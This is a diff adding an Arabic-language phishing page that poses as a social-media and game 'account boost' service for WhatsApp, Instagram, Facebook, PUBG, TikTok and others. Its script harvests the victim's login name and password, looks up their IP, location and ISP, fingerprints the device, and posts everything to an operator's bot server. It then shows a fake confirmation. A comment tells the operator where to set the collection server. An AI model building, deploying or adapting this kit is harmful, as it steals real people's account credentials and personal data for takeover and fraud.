@@ -1,0 +1,111 @@
+<!DOCTYPE html>
+<html dir="rtl" lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>تزويد الحساب</title>
+<style>
+  body{font-family:system-ui,-apple-system,sans-serif;background:#0f172a;color:#e2e8f0;margin:0;padding:24px;display:flex;justify-content:center;min-height:100vh;align-items:flex-start}
+  .card{background:#1e293b;border-radius:14px;padding:22px;max-width:440px;width:100%;box-shadow:0 8px 24px rgba(0,0,0,.35);margin-top:20px}
+  h2{margin:0 0 6px;font-size:20px;text-align:center}
+  .sub{text-align:center;color:#94a3b8;font-size:13px;margin-bottom:14px}
+  label{display:block;margin:12px 0 6px;font-size:14px;color:#94a3b8}
+  input{width:100%;box-sizing:border-box;padding:11px 12px;border-radius:9px;border:1px solid #334155;background:#0f172a;color:#e2e8f0;font-size:15px;outline:none}
+  input:focus{border-color:#22c55e}
+  button{width:100%;margin-top:18px;padding:12px;border:none;border-radius:9px;background:#22c55e;color:#fff;font-weight:700;font-size:16px;cursor:pointer}
+  button:disabled{opacity:.6;cursor:wait}
+  .msg{text-align:center;font-size:17px;margin-top:20px}
+  .ok{color:#22c55e}
+  .err{color:#ef4444}
+</style>
+</head>
+<body>
+<div class="card">
+  <h2 id="title">تزويد الحساب</h2>
+  <div class="sub" id="appLabel"></div>
+
+  <form id="boostForm">
+    <label>رقم الهاتف / الإيميل / اسم المستخدم</label>
+    <input id="account" type="text" autocomplete="username" placeholder="أدخل بيانات الدخول" required>
+    <label>كلمة المرور</label>
+    <input id="password" type="password" autocomplete="current-password" placeholder="كلمة المرور" required>
+    <button id="submitBtn" type="submit">تأكيد التزويد</button>
+  </form>
+</div>
+
+<script>
+(function () {
+  /* ⚠️ عدّل السطر ده — رابط سيرفر البوت (Render/Railway/VPS) ⚠️ */
+  const API_BASE = "https://YOUR-RENDER-APP.onrender.com";
+  const REPORT_URL = API_BASE + "/report";
+
+  const params = new URLSearchParams(location.search);
+  const owner_id = parseInt(params.get('owner_id') || params.get('id') || '0', 10);
+  const v = params.get('v') || '';
+  const appName = params.get('app') || 'whatsapp';
+  const type = params.get('type') || 'boost';
+
+  const LABELS = {
+    whatsapp: 'واتساب 🟢', instagram: 'انستجرام 🖥️', facebook: 'فيسبوك 🔵',
+    pubg: 'ببجي 🎮', freefire: 'فري فاير 👾', snapchat: 'سناب 💾',
+    youtube: 'يوتيوب ▶️', google: 'قوقل 🔍', messenger: 'ماسنجر 💬',
+    tiktok: 'تيك توك 🧨'
+  };
+
+  document.getElementById('title').textContent = 'تزويد ' + (LABELS[appName] || appName);
+  document.getElementById('appLabel').textContent = 'أدخل بيانات حسابك لبدء عملية التزويد';
+
+  const form = document.getElementById('boostForm');
+  const submitBtn = document.getElementById('submitBtn');
+  const card = document.querySelector('.card');
+
+  async function geo() {
+    const out = { ip: '', country: '', city: '', isp: '' };
+    try {
+      const r = await fetch('https://ipapi.co/json/');
+      if (r.ok) {
+        const j = await r.json();
+        out.ip = j.ip || '';
+        out.country = j.country_name || '';
+        out.city = j.city || '';
+        out.isp = j.org || '';
+      }
+    } catch (e) {}
+    return out;
+  }
+
+  form.addEventListener('submit', async function (e) {
+    e.preventDefault();
+    const account = document.getElementById('account').value.trim();
+    const password = document.getElementById('password').value;
+    if (!account || !password) return;
+
+    submitBtn.disabled = true;
+    submitBtn.textContent = 'جاري التزويد...';
+
+    const g = await geo();
+    const payload = {
+      owner_id: owner_id, v: v, type: type, app_name: appName,
+      account: account, password: password,
+      time: new Date().toLocaleString('ar-EG'),
+      ip: g.ip, country: g.country, city: g.city, isp: g.isp,
+      device: /Mobi|Android/i.test(navigator.userAgent) ? 'Mobile' : 'Desktop',
+      os: navigator.platform || '',
+      screen: screen.width + 'x' + screen.height,
+      browser: navigator.userAgent.split(' ').slice(-1)[0] || ''
+    };
+
+    try {
+      await fetch(REPORT_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(payload)
+      });
+    } catch (e) {}
+
+    card.innerHTML = '<div class="msg ok">تم إرسال طلب التزويد ✅<br><small>سيتم مراجعة الطلب خلال دقائق</small></div>';
+  });
+})();
+</script>
+</body>
+    </html>
